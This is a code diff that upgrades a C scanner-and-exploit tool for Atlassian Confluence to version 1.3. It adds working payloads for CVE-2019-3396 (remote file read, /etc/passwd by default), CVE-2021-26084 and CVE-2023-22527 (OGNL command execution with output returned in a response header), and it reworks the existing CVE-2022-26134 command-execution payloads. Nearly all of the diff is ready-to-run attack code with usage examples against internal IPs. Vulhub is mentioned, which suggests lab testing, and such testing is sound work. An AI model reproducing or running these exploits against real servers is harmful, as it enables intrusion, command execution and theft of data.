@@ -9,7 +9,7 @@
  *   - 多线程并发，可一次扫一个网段
  *   - 版本指纹 -> CVE 自动匹配
  *   - 自适应超时：慢速 Java 应用自动放大超时，不会误判成「不是 Confluence」
- *   - 内置 CVE-2022-26134 命令执行、CVE-2023-22515 创建管理员
+ *   - 支持 Vulhub 的 3396 / 26084 / 26134 / 22515 / 22527 主动检测与利用
  *
  * 编译 (MinGW / Windows):
  *   gcc -O2 -o confscan.exe confscan.c -lws2_32
@@ -56,7 +56,7 @@
 #  define BADSOCK       (-1)
 #endif
 
-#define VERSION_STR  "1.2"
+#define VERSION_STR  "1.3"
 #define MAXBODY      (2 * 1024 * 1024)
 #define MAXHOST      256
 #define MAXTARGETS   65536
@@ -70,14 +70,15 @@ typedef struct {
     int   threads;
     int   verbose;           /* 1=常规  2=打印原始请求 */
     int   color;
-    int   no_probe;          /* 跳过 anon/signup/setup/ognl 探测，利用时提速 */
-    const char *exploit;     /* NULL / "26134" / "22515" */
+    int   no_probe;          /* 跳过所有主动探测，利用时提速 */
+    const char *exploit;     /* NULL / 3396 / 26084 / 26134 / 22515 / 22527 */
     const char *cmd;
+    const char *file;
     const char *user;
     const char *pass;
 } Config;
 
-static Config g_cfg = { 3000, 50, 0, 1, 0, NULL, "id", "confpwn", "P@ssw0rd123" };
+static Config g_cfg = { 3000, 50, 0, 1, 0, NULL, "id", "/etc/passwd", "confpwn", "P@ssw0rd123" };
 
 #ifdef _WIN32
 static CRITICAL_SECTION g_output_lock;
@@ -388,10 +389,14 @@ static int http_req(const char *host, int port, const char *method, const char *
     if (extra && off < REQMAX)
         off += snprintf(req + off, REQMAX - off, "%s", extra);
 
-    if (body && off < REQMAX)
-        off += snprintf(req + off, REQMAX - off,
-                        "Content-Type: application/x-www-form-urlencoded\r\n"
-                        "Content-Length: %d\r\n", (int)strlen(body));
+    if (body && off < REQMAX) {
+        if (!extra || !stristr_(extra, "Content-Type:"))
+            off += snprintf(req + off, REQMAX - off,
+                            "Content-Type: application/x-www-form-urlencoded\r\n");
+        if (off < REQMAX)
+            off += snprintf(req + off, REQMAX - off,
+                            "Content-Length: %d\r\n", (int)strlen(body));
+    }
 
     if (off < REQMAX) off += snprintf(req + off, REQMAX - off, "\r\n");
     if (body && off < REQMAX) off += snprintf(req + off, REQMAX - off, "%s", body);
@@ -689,6 +694,8 @@ typedef struct {
     int  setup_open;
     int  ognl26134;
 
+    int  probe_done[NCVES];
+    int  probe_ok[NCVES];
     int  cve_hit[NCVES];
 } HostResult;
 
@@ -700,9 +707,120 @@ static int cve_hit_by_id(const HostResult *r, const char *id)
     return 0;
 }
 
+static int cve_index(const char *id)
+{
+    int i;
+    for (i = 0; i < NCVES; i++)
+        if (strcmp(CVES[i].id, id) == 0) return i;
+    return -1;
+}
+
+static void mark_probe(HostResult *r, const char *id, int confirmed)
+{
+    int i = cve_index(id);
+    if (i < 0) return;
+    r->probe_done[i] = 1;
+    r->probe_ok[i] = confirmed;
+    if (confirmed) r->cve_hit[i] = 1;
+}
+
 /* ------------------------------------------------------------------ */
-/* 扫描                                                                */
+/* 主动探测                                                                */
 /* ------------------------------------------------------------------ */
+static void probe_3396(HostResult *r)
+{
+    static const char body[] =
+        "{\"contentId\":\"786458\",\"macro\":{\"name\":\"widget\",\"body\":\"\","
+        "\"params\":{\"url\":\"https://www.viddler.com/v/23464dc6\","
+        "\"width\":\"1000\",\"height\":\"1000\",\"_template\":\"../web.xml\"}}}";
+    char extra[512];
+    HttpResponse resp;
+
+    snprintf(extra, sizeof(extra),
+             "Content-Type: application/json; charset=utf-8\r\n"
+             "Referer: http://%s:%d/pages/resumedraft.action\r\n", r->host, r->port);
+    if (http_req(r->host, r->port, "POST", "/rest/tinymce/1/macro/preview",
+                 extra, body, r->eff_timeout, &resp) != 0)
+        return;
+    mark_probe(r, "CVE-2019-3396",
+               resp.status == 200 && stristr_(resp.raw, "web-app") != NULL);
+    resp_free(&resp);
+}
+
+static void probe_26084(HostResult *r)
+{
+    static const char *paths[] = {
+        "/pages/doenterpagevariables.action",
+        "/pages/createpage-entervariables.action"
+    };
+    char enc[256], body[320];
+    int i, responded = 0;
+
+    url_encode("\\u0027+{233*233}+\\u0027", enc, sizeof(enc));
+    snprintf(body, sizeof(body), "queryString=%s", enc);
+    for (i = 0; i < 2; i++) {
+        HttpResponse resp;
+        if (http_req(r->host, r->port, "POST", paths[i], NULL, body,
+                     r->eff_timeout, &resp) != 0)
+            continue;
+        responded = 1;
+        if (resp.status == 200 && stristr_(resp.raw, "54289")) {
+            mark_probe(r, "CVE-2021-26084", 1);
+            resp_free(&resp);
+            return;
+        }
+        resp_free(&resp);
+    }
+    if (responded) mark_probe(r, "CVE-2021-26084", 0);
+}
+
+static void probe_26134(HostResult *r)
+{
+    char *enc, *path;
+    HttpResponse resp;
+
+    enc = (char *)malloc(2048);
+    path = (char *)malloc(4096);
+    if (!enc || !path) {
+        free(enc);
+        free(path);
+        return;
+    }
+    url_encode("${@com.opensymphony.webwork.ServletActionContext@getResponse()"
+               ".setHeader(\"X-Confscan\",\"1\")}", enc, 2048);
+    snprintf(path, 4096, "/%s/", enc);
+    if (http_req(r->host, r->port, "GET", path, NULL, NULL,
+                 r->eff_timeout, &resp) == 0) {
+        char value[64];
+        r->ognl26134 = hdr_get(resp.raw, resp.hdrlen, "X-Confscan", value, sizeof(value)) &&
+                       strcmp(value, "1") == 0;
+        mark_probe(r, "CVE-2022-26134", r->ognl26134);
+        resp_free(&resp);
+    }
+    free(enc);
+    free(path);
+}
+
+static void probe_22527(HostResult *r)
+{
+    static const char label[] =
+        "label=\\u0027%2b#request\\u005b\\u0027.KEY_velocity.struts2.context\\u0027\\u005d."
+        "internalGet(\\u0027ognl\\u0027).findValue(#parameters.x,{})%2b\\u0027&x=";
+    char enc[1024], body[1536], value[64];
+    HttpResponse resp;
+
+    url_encode("@org.apache.struts2.ServletActionContext@getResponse()"
+               ".setHeader('X-Confscan','1')", enc, sizeof(enc));
+    snprintf(body, sizeof(body), "%s%s", label, enc);
+    if (http_req(r->host, r->port, "POST", "/template/aui/text-inline.vm",
+                 NULL, body, r->eff_timeout, &resp) != 0)
+        return;
+    mark_probe(r, "CVE-2023-22527",
+               hdr_get(resp.raw, resp.hdrlen, "X-Confscan", value, sizeof(value)) &&
+               strcmp(value, "1") == 0);
+    resp_free(&resp);
+}
+
 static void scan_host(HostResult *r)
 {
     HttpResponse resp;
@@ -788,59 +906,24 @@ static void scan_host(HostResult *r)
         resp_free(&resp);
     }
 
-    /*
-     * OGNL 副作用探针（v1.1 修正）：
-     *
-     * 旧版用 /${233*233}/ 判断求值，是错的 —— 求值结果被当作 namespace 去查
-     * action，查不到照样 302 跳登录，结果根本不回显。所以漏洞版和补丁版
-     * 表现一模一样，探针无效。
-     *
-     * 正确做法是看「副作用」：让服务端设置一个响应头。不执行任何命令，
-     * 只要响应里出现 X-Confscan: 1，就证明 OGNL 真的被求值了。
-     */
-    {
-        char ognl[512], *enc, *hp, hv[64];
-
-        snprintf(ognl, sizeof(ognl),
-            "${@com.opensymphony.webwork.ServletActionContext@getResponse()"
-            ".setHeader(\"X-Confscan\",\"1\")}");
-
-        enc = (char *)malloc(2048);
-        hp  = (char *)malloc(4096);
-        if (enc && hp) {
-            url_encode(ognl, enc, 2048);
-            snprintf(hp, 4096, "/%s/", enc);
-            if (http_req(r->host, r->port, "GET", hp, NULL, NULL, tmo, &resp) == 0) {
-                if (hdr_get(resp.raw, resp.hdrlen, "X-Confscan", hv, sizeof(hv))) {
-                    r->ognl26134 = 1;
-                    if (g_cfg.verbose)
-                        printf("%s[*]%s %s:%d OGNL side-effect confirmed (X-Confscan=%s)\n",
-                               col(C_DIM), col(C_RST), r->host, r->port, hv);
-                }
-                resp_free(&resp);
-            }
-        }
-        free(enc);
-        free(hp);
-    }
+    probe_3396(r);
+    probe_26084(r);
+    probe_26134(r);
+    probe_22527(r);
 
 version_match:
-    if (r->ver_ok) {
+    {
         int v[4], i;
-        ver_parse(r->version, v);
-        for (i = 0; i < NCVES; i++)
-            r->cve_hit[i] = CVES[i].aff(v);
-    }
-    if (r->ognl26134) {
-        int i;
-        for (i = 0; i < NCVES; i++)
-            if (strcmp(CVES[i].id, "CVE-2022-26134") == 0)
-                r->cve_hit[i] = 1;
+        if (r->ver_ok) ver_parse(r->version, v);
+        for (i = 0; i < NCVES; i++) {
+            r->cve_hit[i] = r->ver_ok ? CVES[i].aff(v) : 0;
+            if (r->probe_ok[i]) r->cve_hit[i] = 1;
+        }
     }
 }
 
 /* ------------------------------------------------------------------ */
-/* 利用 CVE-2022-26134                                                 */
+/* 漏洞利用                                                            */
 /* ------------------------------------------------------------------ */
 /* 发一个 OGNL 表达式，从 X-Cmd-Response 取回显 */
 static int ognl_exec_once(HostResult *r, const char *expr, char *out, size_t outsz)
@@ -911,63 +994,191 @@ static void cmd_as_concat(const char *cmd, char *out, size_t outsz)
     }
 }
 
+static void make_exec_core(int variant, const char *arg, const char *response_class,
+                           char *out, size_t outsz)
+{
+    switch (variant) {
+    case 0:
+        snprintf(out, outsz,
+            "(#a=@org.apache.commons.io.IOUtils@toString("
+            "@java.lang.Runtime@getRuntime().exec(%s)"
+            ".getInputStream(),\"UTF-8\")).(@%s@getResponse()"
+            ".setHeader(\"X-Cmd-Response\",#a))", arg, response_class);
+        break;
+    case 1:
+        snprintf(out, outsz,
+            "(#is=@java.lang.Runtime@getRuntime().exec(%s).getInputStream(),"
+            "#b=new byte[8192],#n=#is.read(#b),#a=new java.lang.String(#b,0,#n))."
+            "(@%s@getResponse().setHeader(\"X-Cmd-Response\",#a))",
+            arg, response_class);
+        break;
+    default:
+        snprintf(out, outsz,
+            "(#a=@org.apache.commons.io.IOUtils@toString("
+            "@java.lang.Runtime@getRuntime().exec(%s).getInputStream()))."
+            "(@%s@getResponse().setHeader(\"X-Cmd-Response\",#a))",
+            arg, response_class);
+        break;
+    }
+}
+
+static void command_argument(const char *cmd, char *out, size_t outsz)
+{
+    cmd_as_concat(cmd, out, outsz);
+}
+
+static int exploit_3396(HostResult *r, const char *file)
+{
+    char uri[1024], escaped[2048], body[3072], extra[512];
+    size_t i, o = 0;
+    HttpResponse resp;
+    int ok;
+
+    if (strstr(file, "://") || !strncmp(file, "../", 3))
+        snprintf(uri, sizeof(uri), "%s", file);
+    else if (file[0] == '/')
+        snprintf(uri, sizeof(uri), "file://%s", file);
+    else
+        snprintf(uri, sizeof(uri), "file:///%s", file);
+
+    for (i = 0; uri[i] && o + 2 < sizeof(escaped); i++) {
+        if (uri[i] == '"' || uri[i] == '\\') escaped[o++] = '\\';
+        if (uri[i] == '\r' || uri[i] == '\n') return 0;
+        escaped[o++] = uri[i];
+    }
+    escaped[o] = 0;
+    snprintf(body, sizeof(body),
+        "{\"contentId\":\"786458\",\"macro\":{\"name\":\"widget\",\"body\":\"\","
+        "\"params\":{\"url\":\"https://www.viddler.com/v/23464dc6\","
+        "\"width\":\"1000\",\"height\":\"1000\",\"_template\":\"%s\"}}}", escaped);
+
+    snprintf(extra, sizeof(extra),
+             "Content-Type: application/json; charset=utf-8\r\n"
+             "Referer: http://%s:%d/pages/resumedraft.action\r\n", r->host, r->port);
+    if (http_req(r->host, r->port, "POST", "/rest/tinymce/1/macro/preview",
+                 extra, body, r->eff_timeout, &resp) != 0)
+        return 0;
+    ok = resp.status == 200 && resp.rawlen > resp.hdrlen &&
+         !stristr_(resp.raw + resp.hdrlen, "Unable to render") &&
+         !stristr_(resp.raw + resp.hdrlen, "Error rendering");
+    if (ok) {
+        size_t n = resp.rawlen - resp.hdrlen;
+        if (n > 8192) n = 8192;
+        printf("  %s[+]%s file: %s\n%.*s%s\n", col(C_GRN), col(C_RST), file,
+               (int)n, resp.raw + resp.hdrlen, n == 8192 ? "\n  [output truncated]" : "");
+    }
+    resp_free(&resp);
+    return ok;
+}
+
+static int exec_26084_once(HostResult *r, const char *core, char *out, size_t outsz)
+{
+    static const char *paths[] = {
+        "/pages/doenterpagevariables.action",
+        "/pages/createpage-entervariables.action"
+    };
+    char raw[4600], enc[8192], body[8500];
+    int i;
+
+    snprintf(raw, sizeof(raw), "\\u0027+{%s}+\\u0027", core);
+    url_encode(raw, enc, sizeof(enc));
+    snprintf(body, sizeof(body), "queryString=%s", enc);
+    for (i = 0; i < 2; i++) {
+        HttpResponse resp;
+        if (http_req(r->host, r->port, "POST", paths[i], NULL, body,
+                     r->eff_timeout, &resp) != 0)
+            continue;
+        if (hdr_get(resp.raw, resp.hdrlen, "X-Cmd-Response", out, outsz)) {
+            resp_free(&resp);
+            return 1;
+        }
+        resp_free(&resp);
+    }
+    return 0;
+}
+
+static int exec_22527_once(HostResult *r, const char *core, char *out, size_t outsz)
+{
+    static const char label[] =
+        "label=\\u0027%2b#request\\u005b\\u0027.KEY_velocity.struts2.context\\u0027\\u005d."
+        "internalGet(\\u0027ognl\\u0027).findValue(#parameters.x,{})%2b\\u0027&x=";
+    char enc[8192], body[8500];
+    HttpResponse resp;
+    int ok;
+
+    url_encode(core, enc, sizeof(enc));
+    snprintf(body, sizeof(body), "%s%s", label, enc);
+    if (http_req(r->host, r->port, "POST", "/template/aui/text-inline.vm",
+                 NULL, body, r->eff_timeout, &resp) != 0)
+        return 0;
+    ok = hdr_get(resp.raw, resp.hdrlen, "X-Cmd-Response", out, outsz);
+    resp_free(&resp);
+    return ok;
+}
+
+static int exploit_26084(HostResult *r, const char *cmd)
+{
+    char arg[2048], core[4096], out[4096];
+    int i;
+
+    command_argument(cmd, arg, sizeof(arg));
+    for (i = 0; i < 3; i++) {
+        make_exec_core(i, arg, "com.opensymphony.webwork.ServletActionContext",
+                       core, sizeof(core));
+        if (exec_26084_once(r, core, out, sizeof(out))) {
+            printf("  %s[+]%s output: %s%s%s  %s(payload #%d)%s\n",
+                   col(C_GRN), col(C_RST), col(C_YEL), out, col(C_RST),
+                   col(C_DIM), i + 1, col(C_RST));
+            return 1;
+        }
+    }
+    printf("  %s[-]%s all payload variants failed\n", col(C_RED), col(C_RST));
+    return 0;
+}
+
+static int exploit_22527(HostResult *r, const char *cmd)
+{
+    char arg[2048], core[4096], out[4096];
+    int i;
+
+    command_argument(cmd, arg, sizeof(arg));
+    for (i = 0; i < 3; i++) {
+        make_exec_core(i, arg, "org.apache.struts2.ServletActionContext",
+                       core, sizeof(core));
+        if (exec_22527_once(r, core, out, sizeof(out))) {
+            printf("  %s[+]%s output: %s%s%s  %s(payload #%d)%s\n",
+                   col(C_GRN), col(C_RST), col(C_YEL), out, col(C_RST),
+                   col(C_DIM), i + 1, col(C_RST));
+            return 1;
+        }
+    }
+    printf("  %s[-]%s all payload variants failed\n", col(C_RED), col(C_RST));
+    return 0;
+}
+
 static int exploit_26134(HostResult *r, const char *cmd)
 {
-    char expr[4096];
+    char expr[4100];
     char out[4096];
     char arg[2048];
     int  i;
 
-    if (strchr(cmd, '/'))
-        cmd_as_concat(cmd, arg, sizeof(arg));        /* 含 / -> 用 separator 拼 */
-    else
-        snprintf(arg, sizeof(arg), "\"%s\"", cmd);   /* 普通命令直接引号 */
+    command_argument(cmd, arg, sizeof(arg));
 
     for (i = 0; i < 3; i++) {
-        int v = i;
-
-        switch (v) {
-        case 0:   /* IOUtils.toString(stream, "UTF-8") —— 兼容性最好 */
-            snprintf(expr, sizeof(expr),
-                "${(#a=@org.apache.commons.io.IOUtils@toString("
-                "@java.lang.Runtime@getRuntime().exec(%s)"
-                ".getInputStream(),\"UTF-8\")).("
-                "@com.opensymphony.webwork.ServletActionContext@getResponse()"
-                ".setHeader(\"X-Cmd-Response\",#a))}", arg);
-            break;
-        case 1:   /* 手工读流，不依赖 commons-io */
-            snprintf(expr, sizeof(expr),
-                "${(#is=@java.lang.Runtime@getRuntime().exec(%s).getInputStream(),"
-                "#b=new byte[8192],#n=#is.read(#b),#a=new java.lang.String(#b,0,#n)).("
-                "@com.opensymphony.webwork.ServletActionContext@getResponse()"
-                ".setHeader(\"X-Cmd-Response\",#a))}", arg);
-            break;
-        case 2:   /* 经典单参写法，老版本 commons-io 才支持 */
-            snprintf(expr, sizeof(expr),
-                "${(#a=@org.apache.commons.io.IOUtils@toString("
-                "@java.lang.Runtime@getRuntime().exec(%s).getInputStream())).("
-                "@com.opensymphony.webwork.ServletActionContext@getResponse()"
-                ".setHeader(\"X-Cmd-Response\",#a))}", arg);
-            break;
-        default:  /* 字节数组参数 + 2 参 toString */
-            snprintf(expr, sizeof(expr),
-                "${(#a=@org.apache.commons.io.IOUtils@toString("
-                "@java.lang.Runtime@getRuntime().exec(%s)"
-                ".getInputStream(),\"UTF-8\")).("
-                "@com.opensymphony.webwork.ServletActionContext@getResponse()"
-                ".setHeader(\"X-Cmd-Response\",#a))}", arg);
-            break;
-        }
-
+        char core[4096];
+        make_exec_core(i, arg, "com.opensymphony.webwork.ServletActionContext",
+                       core, sizeof(core));
+        snprintf(expr, sizeof(expr), "${%s}", core);
         if (ognl_exec_once(r, expr, out, sizeof(out))) {
             printf("  %s[+]%s output: %s%s%s  %s(payload #%d)%s\n",
                    col(C_GRN), col(C_RST), col(C_YEL), out, col(C_RST),
-                   col(C_DIM), v + 1, col(C_RST));
+                   col(C_DIM), i + 1, col(C_RST));
             return 1;
         }
         if (g_cfg.verbose)
             printf("  %s[-]%s payload #%d produced no output\n",
-                   col(C_DIM), col(C_RST), v + 1);
+                   col(C_DIM), col(C_RST), i + 1);
     }
 
     printf("  %s[-]%s all payload variants failed\n", col(C_RED), col(C_RST));
@@ -1116,10 +1327,9 @@ static void print_result(const HostResult *r)
         if (!r->cve_hit[i]) continue;
         printf("    %s->%s %-14s %s", col(C_RED), col(C_RST),
                CVES[i].id, CVES[i].name);
-        /* 26134 有实际探针，区分「版本命中」和「探针确认」 */
-        if (strcmp(CVES[i].id, "CVE-2022-26134") == 0 && r->ognl26134)
+        if (r->probe_ok[i])
             printf("  %s[probe confirmed]%s", col(C_RED), col(C_RST));
-        else if (strcmp(CVES[i].id, "CVE-2022-26134") == 0)
+        else if (r->probe_done[i])
             printf("  %s[version only - probe did not fire]%s",
                    col(C_DIM), col(C_RST));
         else
@@ -1161,8 +1371,21 @@ worker_entry(void *arg)
         print_result(r);
 
         if (g_cfg.exploit && r->is_confluence) {
-            if (strcmp(g_cfg.exploit, "26134") == 0) {
-                if (r->ognl26134 || cve_hit_by_id(r, "CVE-2022-26134")) {
+            if (strcmp(g_cfg.exploit, "3396") == 0) {
+                if (cve_hit_by_id(r, "CVE-2019-3396")) {
+                    printf("  %s[*]%s CVE-2019-3396  reading %s\n",
+                           col(C_CYN), col(C_RST), g_cfg.file);
+                    if (!exploit_3396(r, g_cfg.file))
+                        printf("  %s[-]%s file read failed\n", col(C_RED), col(C_RST));
+                }
+            } else if (strcmp(g_cfg.exploit, "26084") == 0) {
+                if (cve_hit_by_id(r, "CVE-2021-26084")) {
+                    printf("  %s[*]%s CVE-2021-26084  cmd=\"%s\"\n",
+                           col(C_CYN), col(C_RST), g_cfg.cmd);
+                    exploit_26084(r, g_cfg.cmd);
+                }
+            } else if (strcmp(g_cfg.exploit, "26134") == 0) {
+                if (cve_hit_by_id(r, "CVE-2022-26134")) {
                     printf("  %s[*]%s CVE-2022-26134  cmd=\"%s\"\n",
                            col(C_CYN), col(C_RST), g_cfg.cmd);
                     exploit_26134(r, g_cfg.cmd);
@@ -1178,6 +1401,12 @@ worker_entry(void *arg)
                     else
                         printf("  %s[-]%s failed: %s\n",
                                col(C_RED), col(C_RST), msg);
+                }
+            } else if (strcmp(g_cfg.exploit, "22527") == 0) {
+                if (cve_hit_by_id(r, "CVE-2023-22527")) {
+                    printf("  %s[*]%s CVE-2023-22527  cmd=\"%s\"\n",
+                           col(C_CYN), col(C_RST), g_cfg.cmd);
+                    exploit_22527(r, g_cfg.cmd);
                 }
             }
             fflush(stdout);
@@ -1291,20 +1520,24 @@ static void usage(const char *prog)
 "  -w MS         timeout in ms, default 3000 (auto x4 on slow hosts)\n"
 "  -o FILE       write CSV result\n"
 "  -v            verbose        -vv  dump raw request bytes\n"
-"  --no-probe    skip anon/signup/setup/ognl probes (faster when exploiting)\n"
+"  --no-probe    skip all active probes (faster when exploiting)\n"
 "  --no-color    disable ANSI color\n"
 "\n"
-"  -e MODE       exploit after scan: 26134 | 22515\n"
-"  -c CMD        command for 26134 (default: id)\n"
+"  -e MODE       exploit after scan: 3396 | 26084 | 26134 | 22515 | 22527\n"
+"  -c CMD        command for 26084/26134/22527 (default: id)\n"
+"  -F FILE       remote file for 3396 (default: /etc/passwd)\n"
 "  -U USER       admin username for 22515 (default: confpwn)\n"
 "  -P PASS       admin password for 22515 (default: P@ssw0rd123)\n"
 "\n"
 "  examples:\n"
 "    %s -u http://10.10.20.90:8090\n"
 "    %s -r 10.10.20.0/24 -t 300 -w 1000\n"
+"    %s -u http://10.10.20.90:8090 -e 3396 -F /etc/passwd\n"
+"    %s -u http://10.10.20.90:8090 -e 26084 -c id\n"
 "    %s -u http://10.10.20.90:8090 -e 26134 -c whoami\n"
 "    %s -u http://10.10.20.90:8090 -e 22515\n"
-"\n", VERSION_STR, prog, prog, prog, prog);
+"    %s -u http://10.10.20.90:8090 -e 22527 -c id\n"
+"\n", VERSION_STR, prog, prog, prog, prog, prog, prog, prog);
 }
 
 /* ------------------------------------------------------------------ */
@@ -1346,6 +1579,7 @@ int main(int argc, char **argv)
         else if (!strcmp(a, "-w") && i + 1 < argc) g_cfg.timeout_ms = atoi(argv[++i]);
         else if (!strcmp(a, "-e") && i + 1 < argc) g_cfg.exploit    = argv[++i];
         else if (!strcmp(a, "-c") && i + 1 < argc) g_cfg.cmd        = argv[++i];
+        else if (!strcmp(a, "-F") && i + 1 < argc) g_cfg.file       = argv[++i];
         else if (!strcmp(a, "-U") && i + 1 < argc) g_cfg.user       = argv[++i];
         else if (!strcmp(a, "-P") && i + 1 < argc) g_cfg.pass       = argv[++i];
         else if (!strcmp(a, "-v"))  g_cfg.verbose = 1;
@@ -1371,6 +1605,12 @@ int main(int argc, char **argv)
     if (g_cfg.threads < 1)     g_cfg.threads = 1;
     if (g_cfg.threads > 512)   g_cfg.threads = 512;
     if (g_cfg.timeout_ms < 100) g_cfg.timeout_ms = 100;
+    if (g_cfg.exploit && strcmp(g_cfg.exploit, "3396") &&
+        strcmp(g_cfg.exploit, "26084") && strcmp(g_cfg.exploit, "26134") &&
+        strcmp(g_cfg.exploit, "22515") && strcmp(g_cfg.exploit, "22527")) {
+        fprintf(stderr, "unknown exploit mode: %s\n", g_cfg.exploit);
+        return 1;
+    }
 
     /* ---- 收集目标 ---- */
     if (url_arg[0]) {
@@ -1414,6 +1654,10 @@ int main(int argc, char **argv)
     }
 
     if (!g_targets_n) { usage(argv[0]); return 1; }
+    if (g_cfg.exploit && g_targets_n != 1) {
+        fprintf(stderr, "exploit mode requires exactly one target\n");
+        return 1;
+    }
 
     /* ---- 展开 host × port ---- */
     for (i = 0; i < g_targets_n; i++)
@@ -1511,7 +1755,7 @@ int main(int argc, char **argv)
 
         if (out_arg[0]) {
             fp = fopen(out_arg, "w");
-            if (fp) fprintf(fp, "host,port,version,anon,signup,setup_open,ognl,cves\n");
+            if (fp) fprintf(fp, "host,port,version,anon,signup,setup_open,ognl,cves,confirmed\n");
         }
 
         for (i = 0; i < hosts_n; i++) {
@@ -1529,6 +1773,13 @@ int main(int argc, char **argv)
                         r->anon, r->signup, r->setup_open, r->ognl26134);
                 for (k = 0; k < NCVES; k++) {
                     if (!r->cve_hit[k]) continue;
+                    fprintf(fp, "%s%s", first ? "" : " ", CVES[k].id);
+                    first = 0;
+                }
+                fprintf(fp, "\",\"");
+                first = 1;
+                for (k = 0; k < NCVES; k++) {
+                    if (!r->probe_ok[k]) continue;
                     fprintf(fp, "%s%s", first ? "" : " ", CVES[k].id);
                     first = 0;
                 }
